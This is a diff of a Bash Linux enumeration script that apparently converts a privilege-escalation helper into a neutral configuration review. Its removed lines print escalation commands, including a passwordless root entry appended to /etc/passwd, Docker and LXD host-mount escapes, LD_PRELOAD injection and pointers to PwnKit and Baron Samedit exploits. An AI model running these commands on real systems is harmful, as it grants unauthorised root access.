     echo -e "\e[00;31m[-] Useful file locations:\e[00m"
     for bin in nc netcat wget nmap gcc curl python python3 perl; do
-        which "$bin" 2>/dev/null
+        command -v "$bin" 2>/dev/null
     done
     echo ""
     
@@ -992,7 +689,7 @@ interesting_files() {
     echo ""
     
     # SUID files - OPTIMIZED: use -maxdepth and limit results
-    # Cache results to avoid duplication in privesc analysis
+    # Cache results to avoid duplication in the review
     echo -e "\e[00;31m[-] SUID files (limited to $MAX_FIND_RESULTS):\e[00m"
     local suid_output
     suid_output=$(safe_find / -maxdepth "$MAX_FIND_DEPTH" -perm -4000 -type f 2>/dev/null)
@@ -1000,7 +697,6 @@ interesting_files() {
     # Store in cache
     while IFS= read -r suidfile; do
         [ -n "$suidfile" ] && CACHED_SUID_FILES+=("$suidfile")
-        [ -n "$suidfile" ] && CACHED_SUID_BINARIES+=("$(basename "$suidfile")")
     done <<< "$suid_output"
     
     # Display with ls -la
@@ -1028,7 +724,7 @@ interesting_files() {
     cap_output=$(getcap -r / 2>/dev/null || /sbin/getcap -r / 2>/dev/null)
     print_if_exists "\e[00;31m[-] Files with POSIX capabilities:\e[00m" "$cap_output"
     
-    # Cache for privesc analysis (store in associative array: binary -> capabilities)
+    # Cache for the review (store in associative array: binary -> capabilities)
     if [ -n "$cap_output" ]; then
         while IFS= read -r line; do
             [ -z "$line" ] && continue
@@ -1061,17 +757,17 @@ interesting_files() {
         
         # World-writable files - focus on critical paths and cache results
         echo -e "\e[00;31m[-] World-writable files in critical paths:\e[00m"
-        # Scan critical directories for privilege escalation analysis
+        # Sample selected directories for the review
         while IFS= read -r wwfile; do
             CACHED_WRITABLE_CRITICAL+=("$wwfile")
             ls -la "$wwfile" 2>/dev/null
         done < <(find /etc /usr/local/bin /usr/local/sbin /opt -maxdepth 3 -perm -0002 -type f 2>/dev/null | head -40)
         
         # Also show sample from /home and /var/www if in thorough mode
-        find /home /var/www -maxdepth 3 -perm -0002 -type f 2>/dev/null | head -10 | while read -r wwfile; do
+        while IFS= read -r wwfile; do
             CACHED_WRITABLE_CRITICAL+=("$wwfile")
             ls -la "$wwfile" 2>/dev/null
-        done
+        done < <(find /home /var/www -maxdepth 3 -perm -0002 -type f 2>/dev/null | head -10)
         echo ""
         
         pause
@@ -1091,12 +787,12 @@ interesting_files() {
     
     # Keyword search - optimized
     if [ -n "$keyword" ]; then
-        echo -e "\e[00;31m[-] Searching for keyword '$keyword' in config files...\e[00m"
-        safe_find / -maxdepth 4 -name "*.conf" -type f -exec grep -Il "$keyword" {} \; 2>/dev/null
+        echo -e "\e[00;31m[-] Searching for keyword in config files...\e[00m"
+        safe_find / -maxdepth 4 -name "*.conf" -type f -exec grep -Il -- "$keyword" {} \; 2>/dev/null
         echo ""
         
-        echo -e "\e[00;31m[-] Searching for keyword '$keyword' in log files...\e[00m"
-        safe_find /var/log -maxdepth 3 -name "*.log" -type f -exec grep -Il "$keyword" {} \; 2>/dev/null
+        echo -e "\e[00;31m[-] Searching for keyword in log files...\e[00m"
+        safe_find /var/log -maxdepth 3 -name "*.log" -type f -exec grep -Il -- "$keyword" {} \; 2>/dev/null
         echo ""
     fi
     
@@ -1121,7 +817,7 @@ docker_checks() {
         echo -e "\e[00;31m[-] Docker version:\e[00m"
         docker --version 2>/dev/null
         echo -e "\e[00;31m[-] Docker containers:\e[00m"
-        docker ps -a 2>/dev/null
+        docker ps -a --format "table {{.ID}}\t{{.Image}}\t{{.Status}}\t{{.Names}}" 2>/dev/null
         echo ""
     fi
     
@@ -1148,469 +844,142 @@ docker_checks() {
 }
 
 #=============================================================================
-# PRIVILEGE ESCALATION ANALYSIS (aggregates cached findings)
+# REVIEW SUMMARY
 #=============================================================================
+# Each item stays intact, including its supporting text. The renderer owns
+# the counts, so neither a pipeline nor a check's exit status decides them.
+record_finding() {
+    local severity=$1 item=$2 detail=${3:-}
+    if [[ -n $detail ]]; then
+        item+=$'\n    '"${detail//$'\n'/$'\n    '}"
+    fi
+    case $severity in
+        CRITICAL) critical_rows+=("$item") ;;
+        HIGH)     high_rows+=("$item") ;;
+        MEDIUM)   medium_rows+=("$item") ;;
+        *) printf 'Unknown review severity: %s\n' "$severity" >&2; return 1 ;;
+    esac
+}
 
-# Analyze kernel for known vulnerabilities
-analyze_kernel_vulns() {
-    [ -z "$CACHED_KERNEL_VERSION" ] && return 1
-    
-    local found=0
-    
-    for kver in "${!KERNEL_EXPLOITS[@]}"; do
-        if [[ "$CACHED_KERNEL_VERSION" == "$kver" ]]; then
-            local exploit_info="${KERNEL_EXPLOITS[$kver]}"
-            local exploit_name=$(echo "$exploit_info" | cut -d'|' -f1)
-            local cve=$(echo "$exploit_info" | cut -d'|' -f2)
-            echo -e "\e[00;31m[HIGH] Kernel Exploit: $exploit_name ($cve)\e[00m"
-            echo -e "\e[00;90m       Kernel: $CACHED_KERNEL_FULL\e[00m"
-            echo -e "\e[00;33m       Search: https://www.exploit-db.com/search?cve=$cve\e[00m"
-            echo ""
-            ((PRIVESC_FINDINGS++))
-            found=1
+print_section() {
+    local severity=$1
+    shift
+    printf '\n### %s (%d) ###\n' "$severity" "$#"
+    local item
+    for item in "$@"; do
+        printf '[%s] %s\n' "$severity" "$item"
+    done
+}
+
+review_permissions() {
+    local suidfile binary pathdir caps
+    for suidfile in "${CACHED_SUID_FILES[@]}"; do
+        binary=${suidfile##*/}
+        if [[ -n ${SUID_REVIEW_NAMES[$binary]:-} ]]; then
+            record_finding HIGH "Review setuid file permissions" "$suidfile"
         fi
     done
-    
-    # Check for PwnKit (pkexec SUID vulnerability)
-    if [ -u "/usr/bin/pkexec" ] 2>/dev/null; then
-        if command -v pkexec >/dev/null 2>&1; then
-            local pkexec_version=$(pkexec --version 2>&1 | grep -oE '[0-9]+\.[0-9]+' | head -1)
-            if [ -n "$pkexec_version" ]; then
-                # Vulnerable if < 0.120
-                if awk -v ver="$pkexec_version" 'BEGIN{exit(ver<0.120?0:1)}'; then
-                    echo -e "\e[00;31m[CRITICAL] pkexec vulnerable to PwnKit (CVE-2021-4034)\e[00m"
-                    echo -e "\e[00;90m           Version: $pkexec_version (< 0.120)\e[00m"
-                    echo -e "\e[00;33m           Exploit-DB: https://www.exploit-db.com/exploits/50689\e[00m"
-                    echo ""
-                    ((PRIVESC_FINDINGS++))
-                    found=1
-                fi
+
+    # Ordinary write access as root is expected.
+    if (( EUID != 0 )); then
+        for pathdir in /etc/passwd /etc/shadow; do
+            if [[ -w $pathdir ]]; then
+                record_finding CRITICAL "Account file writable by current user" "$pathdir"
             fi
-        fi
+        done
     fi
-    
-    return $found
-}
-
-# Analyze sudo permissions for exploitable commands
-analyze_sudo_exploits() {
-    [ -z "$CACHED_SUDO_OUTPUT" ] && return 1
-    
-    local found=0
-    
-    # Check for NOPASSWD ALL
-    if echo "$CACHED_SUDO_OUTPUT" | grep -q "NOPASSWD.*ALL"; then
-        echo -e "\e[00;31m[CRITICAL] Sudo ALL commands without password\e[00m"
-        echo -e "\e[00;32m           Command: sudo /bin/bash\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        found=1
-    fi
-    
-    # Check for specific exploitable binaries
-    for binary in "${!GTFO_SUID_EXPLOITS[@]}"; do
-        if echo "$CACHED_SUDO_OUTPUT" | grep -qE "NOPASSWD.*/$binary"; then
-            echo -e "\e[00;31m[HIGH] Sudo $binary without password\e[00m"
-            echo -e "\e[00;32m       Exploit:\e[00m"
-            echo -e "\e[00;33m       sudo $binary\e[00m"
-            echo -e "\e[00;90m       ${GTFO_SUID_EXPLOITS[$binary]}\e[00m" | sed 's/^/       /'
-            echo ""
-            ((PRIVESC_FINDINGS++))
-            found=1
-        fi
-    done
-    
-    # Check for LD_PRELOAD/LD_LIBRARY_PATH
-    if echo "$CACHED_SUDO_OUTPUT" | grep -qE "env_keep.*LD_PRELOAD|env_keep.*LD_LIBRARY_PATH"; then
-        echo -e "\e[00;31m[HIGH] LD_PRELOAD/LD_LIBRARY_PATH preserved in sudo\e[00m"
-        echo -e "\e[00;32m       Create malicious .so: gcc -fPIC -shared -o /tmp/x.so x.c\e[00m"
-        echo -e "\e[00;32m       Execute: sudo LD_PRELOAD=/tmp/x.so <any_sudo_command>\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        found=1
-    fi
-    
-    # Check for other dangerous environment variables
-    if echo "$CACHED_SUDO_OUTPUT" | grep -qE "env_keep.*PYTHONPATH|env_keep.*PERL5LIB|env_keep.*RUBYLIB"; then
-        echo -e "\e[00;31m[HIGH] Script library paths preserved in sudo\e[00m"
-        echo -e "\e[00;32m       Can inject malicious Python/Perl/Ruby modules\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        found=1
-    fi
-    
-    # Check for Baron Samedit (CVE-2021-3156) - sudo 1.8.2-1.8.31p2, 1.9.0-1.9.5p1
-    local sudo_version=$(echo "$CACHED_SUDO_OUTPUT" | head -1 | grep -oE '1\.[0-9]+\.[0-9]+p?[0-9]*')
-    if [ -n "$sudo_version" ]; then
-        if echo "$sudo_version" | grep -qE '1\.8\.(2[0-9]|3[01])' || echo "$sudo_version" | grep -qE '1\.9\.[0-5]p[0-1]'; then
-            echo -e "\e[00;31m[CRITICAL] Sudo vulnerable to Baron Samedit (CVE-2021-3156)\e[00m"
-            echo -e "\e[00;90m           Version: $sudo_version\e[00m"
-            echo -e "\e[00;33m           Exploit-DB: https://www.exploit-db.com/exploits/49521\e[00m"
-            echo ""
-            ((PRIVESC_FINDINGS++))
-            found=1
-        fi
-    fi
-    
-    return $found
-}
-
-# Analyze SUID binaries for GTFOBins exploits
-analyze_suid_exploits() {
-    [ ${#CACHED_SUID_BINARIES[@]} -eq 0 ] && return 1
-    
-    local found=0
-    
-    for i in "${!CACHED_SUID_FILES[@]}"; do
-        local suidfile="${CACHED_SUID_FILES[$i]}"
-        local binary="${CACHED_SUID_BINARIES[$i]}"
-        
-        if [[ -n "${GTFO_SUID_EXPLOITS[$binary]}" ]]; then
-            echo -e "\e[00;31m[HIGH] Exploitable SUID: $suidfile\e[00m"
-            echo -e "\e[00;32m       Exploit:\e[00m"
-            echo -e "\e[00;33m       ${GTFO_SUID_EXPLOITS[$binary]}\e[00m" | sed 's/^/       /'
-            echo ""
-            ((PRIVESC_FINDINGS++))
-            found=1
-        fi
-    done
-    
-    return $found
-}
-
-# Analyze PATH for hijacking opportunities and critical file permissions
-analyze_path_hijacking() {
-    local found=0
-    
-    # Check for writable /etc/passwd (critical!)
-    if [ -w "/etc/passwd" ] 2>/dev/null; then
-        echo -e "\e[00;31m[CRITICAL] /etc/passwd is writable!\e[00m"
-        echo -e "\e[00;32m           echo 'hacker::0:0:root:/root:/bin/bash' >> /etc/passwd\e[00m"
-        echo -e "\e[00;32m           su hacker  # No password required\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        found=1
-    fi
-    
-    # Check for writable /etc/shadow
-    if [ -w "/etc/shadow" ] 2>/dev/null; then
-        echo -e "\e[00;31m[CRITICAL] /etc/shadow is writable!\e[00m"
-        echo -e "\e[00;32m           Can modify root password hash directly\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        found=1
-    fi
-    
     # Check for current directory in PATH
     if echo "$CACHED_PATH" | grep -qE '(^|:)\.($|:)|::'; then
-        echo -e "\e[00;31m[HIGH] Current directory (.) in PATH\e[00m"
-        echo -e "\e[00;32m       Create malicious binary in current directory\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        found=1
+        record_finding HIGH "Current directory in PATH"
     fi
-    
-    # Check for writable directories in PATH
-    local path_writable=0
-    echo "$CACHED_PATH" | tr ':' '\n' | while read -r pathdir; do
-        if [ -w "$pathdir" ] 2>/dev/null; then
-            if [ "$path_writable" -eq 0 ]; then
-                echo -e "\e[00;31m[MEDIUM] Writable PATH directory: $pathdir\e[00m"
-                echo -e "\e[00;32m         Place malicious binary (e.g., 'ls') and wait for root execution\e[00m"
-                echo ""
-                path_writable=1
-                found=1
+    if (( EUID != 0 )); then
+        local -a directories
+        IFS=: read -ra directories <<< "$CACHED_PATH"
+        for pathdir in "${directories[@]}"; do
+            if [[ -w $pathdir ]]; then
+                record_finding MEDIUM "PATH directory writable by current user" "$pathdir"
+                break
             fi
-        fi
-    done
-    [ "$path_writable" -eq 1 ] && ((PRIVESC_FINDINGS++))
-    
-    return $found
-}
-
-# Analyze capabilities for privilege escalation
-analyze_capabilities() {
-    [ ${#CACHED_CAPABILITIES[@]} -eq 0 ] && return 1
-    
-    local found=0
-    
+        done
+    fi
     for binary in "${!CACHED_CAPABILITIES[@]}"; do
-        local caps="${CACHED_CAPABILITIES[$binary]}"
+        caps="${CACHED_CAPABILITIES[$binary]}"
         
         case "$caps" in
-            *cap_setuid*)
-                echo -e "\e[00;31m[CRITICAL] CAP_SETUID: $binary\e[00m"
-                echo -e "\e[00;32m           Can escalate to root UID\e[00m"
-                echo ""
-                ((PRIVESC_FINDINGS++))
-                found=1
-                ;;
-            *cap_dac_read_search*)
-                echo -e "\e[00;31m[HIGH] CAP_DAC_READ_SEARCH: $binary\e[00m"
-                echo -e "\e[00;32m       Can read any file (e.g., /etc/shadow)\e[00m"
-                echo ""
-                ((PRIVESC_FINDINGS++))
-                found=1
-                ;;
-            *cap_sys_admin*)
-                echo -e "\e[00;31m[HIGH] CAP_SYS_ADMIN: $binary\e[00m"
-                echo -e "\e[00;32m       Can mount filesystems / escape containers\e[00m"
-                echo ""
-                ((PRIVESC_FINDINGS++))
-                found=1
-                ;;
-            *cap_sys_ptrace*)
-                echo -e "\e[00;31m[MEDIUM] CAP_SYS_PTRACE: $binary\e[00m"
-                echo -e "\e[00;32m         Can inject into processes\e[00m"
-                echo ""
-                ((PRIVESC_FINDINGS++))
-                found=1
-                ;;
-            *cap_dac_override*)
-                echo -e "\e[00;31m[MEDIUM] CAP_DAC_OVERRIDE: $binary\e[00m"
-                echo -e "\e[00;32m         Can bypass file read/write/execute permission checks\e[00m"
-                echo ""
-                ((PRIVESC_FINDINGS++))
-                found=1
-                ;;
+            *cap_setuid*) record_finding CRITICAL "Review file capabilities" "$binary ($caps)" ;;
+            *cap_dac_read_search*|*cap_sys_admin*) record_finding HIGH "Review file capabilities" "$binary ($caps)" ;;
+            *cap_sys_ptrace*|*cap_dac_override*) record_finding MEDIUM "Review file capabilities" "$binary ($caps)" ;;
         esac
     done
-    
-    return $found
 }
 
-# Analyze cron jobs for writable scripts
-analyze_cron_vectors() {
-    local found=0
-    
+review_schedules() {
     # Check cached writable crons
     if [ -n "$CACHED_WRITABLE_CRONS" ]; then
-        echo -e "\e[00;31m[HIGH] Writable cron files found\e[00m"
-        echo "$CACHED_WRITABLE_CRONS" | head -5
-        echo -e "\e[00;32m       Inject reverse shell for root execution\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        found=1
+        record_finding HIGH "World-writable cron files" "$(head -5 <<< "$CACHED_WRITABLE_CRONS")"
     fi
-    
-    # Check for tar wildcard in cron (common CTF vector)
     if grep -rI "tar.*\*" /etc/cron* 2>/dev/null | head -3 | grep -q .; then
-        echo -e "\e[00;31m[MEDIUM] Tar wildcard injection in cron\e[00m"
-        echo -e "\e[00;32m         Create checkpoint files in backup directory\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        found=1
+        record_finding MEDIUM "Review wildcard use in scheduled archives"
     fi
-    
-    return $found
 }
 
-# Analyze world-writable files for privilege escalation
-analyze_writable_files() {
-    local found=0
-    
-    # Check if we have cached results
-    if [ "${#CACHED_WRITABLE_CRITICAL[@]}" -eq 0 ]; then
+review_writable_files() {
+    local wwfile pattern critical_dir
+    local -A reported_patterns=()
+    if (( ${#CACHED_WRITABLE_CRITICAL[@]} == 0 )); then
         return 0
     fi
-    
-    # Track which file patterns we've already reported to avoid duplicates
-    declare -A reported_patterns
-    
     # Process each writable file
     for wwfile in "${CACHED_WRITABLE_CRITICAL[@]}"; do
-        # Get directory path for pattern matching
-        local dirpath=$(dirname "$wwfile")
-        
-        # Check against exploit database
-        for pattern in "${!WRITABLE_FILE_EXPLOITS[@]}"; do
-            if [[ "$wwfile" == *"$pattern"* ]] || [[ "$dirpath" == *"$pattern"* ]]; then
-                # Avoid duplicate pattern reports
-                if [ -n "${reported_patterns[$pattern]}" ]; then
-                    continue
+        for pattern in "${!WRITABLE_PATH_SEVERITY[@]}"; do
+            if [[ $wwfile == "$pattern" || $wwfile == "$pattern/"* ]]; then
+                if [[ -z ${reported_patterns[$pattern]:-} ]]; then
+                    reported_patterns[$pattern]=1
+                    record_finding "${WRITABLE_PATH_SEVERITY[$pattern]}" "World-writable file under $pattern" "$wwfile"
                 fi
-                reported_patterns[$pattern]=1
-                
-                # Parse exploit info
-                local info="${WRITABLE_FILE_EXPLOITS[$pattern]}"
-                local severity=$(echo "$info" | cut -d'|' -f1)
-                local description=$(echo "$info" | cut -d'|' -f2)
-                local exploit=$(echo "$info" | cut -d'|' -f3-)
-                
-                # Output based on severity
-                if [ "$severity" = "CRITICAL" ]; then
-                    echo -e "\e[00;31m[CRITICAL] World-writable: $pattern\e[00m"
-                    echo -e "\e[00;32m           $description\e[00m"
-                    echo -e "\e[00;33m           $exploit\e[00m"
-                    echo -e "\e[00;90m           File: $wwfile\e[00m"
-                    echo ""
-                    ((PRIVESC_FINDINGS++))
-                    found=1
-                elif [ "$severity" = "HIGH" ]; then
-                    echo -e "\e[00;31m[HIGH] World-writable: $pattern\e[00m"
-                    echo -e "\e[00;32m       $description\e[00m"
-                    echo -e "\e[00;33m       $exploit\e[00m"
-                    echo -e "\e[00;90m       File: $wwfile\e[00m"
-                    echo ""
-                    ((PRIVESC_FINDINGS++))
-                    found=1
-                elif [ "$severity" = "MEDIUM" ]; then
-                    echo -e "\e[00;31m[MEDIUM] World-writable: $pattern\e[00m"
-                    echo -e "\e[00;32m         $description\e[00m"
-                    echo -e "\e[00;33m         $exploit\e[00m"
-                    echo -e "\e[00;90m         File: $wwfile\e[00m"
-                    echo ""
-                    ((PRIVESC_FINDINGS++))
-                    found=1
-                fi
-                
-                # Break after first match to avoid duplicate reports
                 break
             fi
         done
     done
-    
-    # Check for writable directories in critical locations
-    for critical_dir in "/etc/cron.d" "/etc/systemd/system" "/usr/local/bin" "/usr/local/sbin"; do
-        if [ -d "$critical_dir" ] && [ -w "$critical_dir" ] 2>/dev/null; then
-            if [ -z "${reported_patterns[$critical_dir]}" ]; then
-                reported_patterns[$critical_dir]=1
-                echo -e "\e[00;31m[HIGH] Directory writable: $critical_dir\e[00m"
-                echo -e "\e[00;32m       Can create malicious files for privilege escalation\e[00m"
-                echo ""
-                ((PRIVESC_FINDINGS++))
-                found=1
+
+    if (( EUID != 0 )); then
+        for critical_dir in /etc/cron.d /etc/systemd/system /usr/local/bin /usr/local/sbin; do
+            if [[ -d $critical_dir && -w $critical_dir && -z ${reported_patterns[$critical_dir]:-} ]]; then
+                record_finding HIGH "Directory writable by current user" "$critical_dir"
             fi
-        fi
-    done
-    
-    return $found
+        done
+    fi
 }
 
-# Analyze container escape vectors
-analyze_container_breakouts() {
-    local found=0
-    
-    # Check for writable Docker socket (even without docker group)
-    if [ -w "/var/run/docker.sock" ] 2>/dev/null; then
-        echo -e "\e[00;31m[CRITICAL] Docker socket is writable!\e[00m"
-        echo -e "\e[00;32m           docker run -v /:/mnt --rm -it alpine chroot /mnt sh\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        found=1
+review_services() {
+    if (( EUID != 0 )) && [[ -w /var/run/docker.sock ]]; then
+        record_finding CRITICAL "Review Docker socket permissions"
     fi
-    
-    if [ "$IN_DOCKER_GROUP" = "1" ]; then
-        echo -e "\e[00;31m[CRITICAL] Docker group membership\e[00m"
-        echo -e "\e[00;32m           docker run -v /:/mnt --rm -it alpine chroot /mnt sh\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        found=1
+    if [[ $IN_DOCKER_GROUP == 1 ]]; then
+        record_finding CRITICAL "Review Docker group membership"
     fi
-    
-    if [ "$IN_LXD_GROUP" = "1" ]; then
-        echo -e "\e[00;31m[CRITICAL] LXD group membership\e[00m"
-        echo -e "\e[00;32m           lxc init ubuntu:18.04 priv -c security.privileged=true\e[00m"
-        echo -e "\e[00;32m           lxc config device add priv host-root disk source=/ path=/mnt/root\e[00m"
-        echo -e "\e[00;32m           lxc start priv && lxc exec priv /bin/sh\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        found=1
+    if [[ $IN_LXD_GROUP == 1 ]]; then
+        record_finding CRITICAL "Review LXD group membership"
     fi
-    
-    return $found
+    if can_read /etc/exports && grep -v '^#' /etc/exports 2>/dev/null | grep -q "no_root_squash"; then
+        record_finding HIGH "Review root mapping in NFS exports"
+    fi
 }
 
-# Analyze NFS exports for no_root_squash
-analyze_nfs_exploits() {
-    if ! can_read /etc/exports; then
-        return 1
-    fi
-    
-    if grep -v '^#' /etc/exports 2>/dev/null | grep -q "no_root_squash"; then
-        echo -e "\e[00;31m[HIGH] NFS share with no_root_squash\e[00m"
-        grep "no_root_squash" /etc/exports 2>/dev/null | head -3
-        echo -e "\e[00;32m       Mount from attacker machine as root to create SUID binaries\e[00m"
-        echo ""
-        ((PRIVESC_FINDINGS++))
-        return 0
-    fi
-    
-    return 1
-}
+review_summary() {
+    # Bash functions called here share these local arrays for this report only.
+    local -a critical_rows=() high_rows=() medium_rows=()
+    review_permissions
+    review_schedules
+    review_writable_files
+    review_services
 
-# Master privilege escalation summary with severity-based analysis
-privilege_escalation_summary() {
-    echo ""
-    if [ "$QUIET_MODE" = "1" ]; then
-        echo "============================================================"
-        echo "      PRIVILEGE ESCALATION ANALYSIS"
-        echo "============================================================"
-    else
-        echo -e "\e[00;35m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\e[00m"
-        echo -e "\e[00;35m         ⚠️  PRIVILEGE ESCALATION SUMMARY\e[00m"
-        echo -e "\e[00;35m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\e[00m"
-    fi
-    echo ""
-    echo -e "\e[00;33m[*] Analyzing cached enumeration data (no additional scans)...\e[00m"
-    echo ""
-    
-    # Reset counter
-    PRIVESC_FINDINGS=0
-    
-    # CRITICAL findings (instant root)
-    local critical_found=0
-    echo -e "\e[00;31m### CRITICAL FINDINGS (Instant Root Access) ###\e[00m"
-    echo ""
-    analyze_sudo_exploits | grep -E "CRITICAL" && critical_found=1
-    analyze_container_breakouts | grep -E "CRITICAL" && critical_found=1
-    analyze_path_hijacking | grep -E "CRITICAL" && critical_found=1
-    analyze_capabilities | grep -E "CRITICAL" && critical_found=1
-    analyze_writable_files | grep -E "CRITICAL" && critical_found=1
-    [ "$critical_found" -eq 0 ] && echo -e "\e[00;90m[i] No critical findings\e[00m" && echo ""
-    
-    # HIGH priority findings
-    local high_found=0
-    echo -e "\e[00;33m### HIGH PRIORITY (Reliable Exploits) ###\e[00m"
-    echo ""
-    analyze_suid_exploits && high_found=1
-    analyze_sudo_exploits | grep -E "HIGH" && high_found=1
-    analyze_capabilities | grep -E "HIGH" && high_found=1
-    analyze_path_hijacking | grep -E "HIGH" && high_found=1
-    analyze_cron_vectors | grep -E "HIGH" && high_found=1
-    analyze_writable_files | grep -E "HIGH" && high_found=1
-    analyze_nfs_exploits && high_found=1
-    [ "$high_found" -eq 0 ] && echo -e "\e[00;90m[i] No high priority findings\e[00m" && echo ""
-    
-    # MEDIUM priority findings
-    local medium_found=0
-    echo -e "\e[00;90m### MEDIUM PRIORITY (May Require Conditions) ###\e[00m"
-    echo ""
-    analyze_kernel_vulns && medium_found=1
-    analyze_path_hijacking | grep -E "MEDIUM" && medium_found=1
-    analyze_cron_vectors | grep -E "MEDIUM" && medium_found=1
-    analyze_capabilities | grep -E "MEDIUM" && medium_found=1
-    analyze_writable_files | grep -E "MEDIUM" && medium_found=1
-    [ "$medium_found" -eq 0 ] && echo -e "\e[00;90m[i] No medium priority findings\e[00m" && echo ""
-    
-    # Summary footer
-    echo -e "\e[00;31m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\e[00m"
-    if [ "$PRIVESC_FINDINGS" -eq 0 ]; then
-        echo -e "\e[00;32m[✓] Total findings: 0 - No obvious privilege escalation vectors\e[00m"
-        echo -e "\e[00;90m    Note: Manual review still recommended for subtle misconfigurations\e[00m"
-    else
-        echo -e "\e[00;31m[!] Total findings: $PRIVESC_FINDINGS potential privilege escalation vector(s)\e[00m"
-        echo -e "\e[00;33m    Review severity levels above and test in controlled environment\e[00m"
-    fi
-    echo -e "\e[00;90m    Analysis overhead: ~2-3 seconds (aggregation only, zero rescanning)\e[00m"
-    echo -e "\e[00;31m━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\e[00m"
-    echo ""
-    echo -e "\e[00;36mExploitation Resources:\e[00m"
-    echo -e "\e[00;90m  → GTFOBins: https://gtfobins.github.io/\e[00m"
-    echo -e "\e[00;90m  → PayloadsAllTheThings: https://github.com/swisskyrepo/PayloadsAllTheThings\e[00m"
-    echo -e "\e[00;90m  → HackTricks: https://book.hacktricks.xyz/linux-hardening/privilege-escalation\e[00m"
-    echo ""
-    
+    printf '\n=== CONFIGURATION REVIEW ===\n'
+    print_section CRITICAL "${critical_rows[@]}"
+    print_section HIGH "${high_rows[@]}"
+    print_section MEDIUM "${medium_rows[@]}"
+    printf '\nTotal findings: %d\n' "$((${#critical_rows[@]} + ${#high_rows[@]} + ${#medium_rows[@]}))"
+    echo "Counts reflect displayed observations only. Coverage and patch status require review."
     pause
 }
 
@@ -1623,6 +992,7 @@ version_inventory_report() {
     fi
     
     # Collect all versions first
+    VERSION_INVENTORY=()
     collect_all_versions
     
     echo ""
@@ -1653,8 +1023,8 @@ version_inventory_report() {
     # Sort and display all collected versions
     for component in "${!VERSION_INVENTORY[@]}"; do
         local data="${VERSION_INVENTORY[$component]}"
-        local ver=$(echo "$data" | cut -d'|' -f1)
-        local src=$(echo "$data" | cut -d'|' -f2)
+        local ver=${data%%|*}
+        local src=${data#*|}
         
         if [ "$QUIET_MODE" = "1" ]; then
             printf "%-20s | %-15s | %s\n" "$component" "$ver" "$src"
@@ -1674,18 +1044,7 @@ version_inventory_report() {
         echo -e "\e[00;90m------------------------------------------------------------\e[00m"
     fi
     
-    # Critical components warning
-    echo ""
-    if [ "$QUIET_MODE" = "1" ]; then
-        echo "[!] REVIEW THESE VERSIONS AGAINST KNOWN CVEs:"
-    else
-        echo -e "\e[00;31m[!] REVIEW THESE VERSIONS AGAINST KNOWN CVEs:\e[00m"
-    fi
-    echo "    - NVD (NIST): https://nvd.nist.gov/vuln/search"
-    echo "    - CVE Details: https://www.cvedetails.com"
-    echo "    - Exploit-DB:  https://www.exploit-db.com"
-    echo ""
-    
+    echo "Patch status unverified. Compare package builds with distribution advisories."
     pause
 }
 
@@ -1694,7 +1053,7 @@ version_inventory_report() {
 #=============================================================================
 footer() {
     if [ "$QUIET_MODE" = "1" ]; then
-        # Minimal footer for stealth mode (still goes to report)
+        # Minimal footer for quiet mode (still goes to report)
         echo ""
         echo "=== SCAN COMPLETE ==="
         echo "Finished: $(date)"
@@ -1731,20 +1090,41 @@ call_each() {
     interesting_files
     docker_checks
     version_inventory_report  # Version inspection report (if -i enabled)
-    privilege_escalation_summary  # Aggregated privesc analysis from cached findings
+    review_summary
     footer
 }
+
+# Use a private file in the destination directory. Linking it into place
+# only after a successful write prevents clobbering a concurrent report.
+write_report() (
+    local destination=$1 tmp
+    if [[ -e $destination || -L $destination ]]; then
+        printf 'Error: report already exists: %s\n' "$destination" >&2
+        return 1
+    fi
+    tmp=$(mktemp -- "${destination}.tmp.XXXXXXXX") || return 1
+    trap 'rm -f -- "$tmp"' EXIT
+    if [[ $QUIET_MODE == 1 ]]; then
+        exec >/dev/null
+    fi
+    set -o pipefail
+    call_each | tee -- "$tmp" || return 1
+    ln -T -- "$tmp" "$destination"
+)
+
+# Sourcing the script loads the functions without starting a scan.
+[[ ${BASH_SOURCE[0]} == "$0" ]] || return 0
 
 # Parse command line options
 while getopts "k:r:e:stfqih" option; do
     case "${option}" in
         k) keyword=${OPTARG};;
-        r) report=${OPTARG}"-$(date +"%d-%m-%y")";;
-        e) export=${OPTARG};;
-        s) sudopass=1;;
+        r) [[ -n $OPTARG ]] || { echo "Error: -r requires a report name" >&2; exit 2; }
+           report="$OPTARG-$(date +%d-%m-%y)";;
+        e|s) echo "Error: -$option is unsupported. Use -r for a report. No password is needed." >&2; exit 2;;
         t) thorough=1;;
         f) SECTION_DELAY=0; FIND_DELAY=0;;  # Fast mode
-        q) QUIET_MODE=1; RANDOM_DELAY=1;;   # Quiet/Stealth mode
+        q) QUIET_MODE=1;;
         i) INSPECT_VERSIONS=1;;             # Version inspection mode
         h) usage; exit 0;;
         *) usage; exit 1;;
@@ -1757,33 +1137,14 @@ if [ "$QUIET_MODE" = "1" ] && [ -z "$report" ]; then
     exit 1
 fi
 
-# Detect user privilege level
-detect_privileges
-
 # Set low priority for entire script if enabled
 if [ "$LOW_PRIORITY" = "1" ]; then
     renice 19 $$ >/dev/null 2>&1
     ionice -c 3 -p $$ >/dev/null 2>&1
 fi
 
-# Ensure report file path is writable
-if [ -n "$report" ]; then
-    # If report path is absolute and not writable, try to use home directory
-    report_dir=$(dirname "$report")
-    if [ ! -w "$report_dir" ] 2>/dev/null; then
-        echo -e "\e[00;33m[!] Warning: Cannot write to $report_dir, using $HOME instead\e[00m" >&2
-        report="$HOME/$(basename "$report")"
-    fi
-fi
-
-# Run the scan
